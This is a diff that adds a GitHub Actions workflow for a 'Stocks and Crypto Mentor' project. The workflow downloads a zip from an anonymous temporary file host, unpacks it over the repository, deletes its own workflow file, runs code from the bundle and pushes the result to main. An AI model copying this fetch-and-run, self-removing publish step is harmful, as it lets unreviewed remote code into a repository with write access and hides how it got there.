@@ -1,0 +1,47 @@
+name: Bootstrap package publish
+
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: write
+
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Download verified package bundle
+        run: |
+          curl -fsSL --retry 5 --retry-delay 5 --retry-all-errors --max-time 120 -o /tmp/pkg.zip "https://tmpfiles.org/dl/1797663922.b51a4d42b0522a8e/w3AiB0CP41Xe/scm-repo-bundle.zip"
+          echo "7ee15d876aa93f6a6fc085761ceece23a25b036bf618c64ab00466114eb77e38  /tmp/pkg.zip" | sha256sum -c -
+
+      - name: Unpack bundle into repository
+        run: |
+          mkdir -p /tmp/pkg
+          unzip -q /tmp/pkg.zip -d /tmp/pkg
+          test -f /tmp/pkg/mentor.py
+          test -f /tmp/pkg/knowledge/plan.json
+          cp -a /tmp/pkg/. .
+          rm -f .github/workflows/publish.yml
+          chmod +x Install-Mac.command mentor.py tools/build_release.py
+
+      - name: Run test suite
+        run: python3 -m unittest discover -s tests -v
+
+      - name: Build release ZIPs
+        run: python3 tools/build_release.py
+
+      - name: Commit and push
+        run: |
+          git config user.name "Moon Buff"
+          git config user.email "Moonbuff1.0@outlook.com"
+          git add -A
+          if git diff --cached --quiet; then
+            echo "No changes to publish."
+            exit 0
+          fi
+          git commit -m "Publish Stocks and Crypto Mentor v1.0.0"
+          git push origin HEAD:main
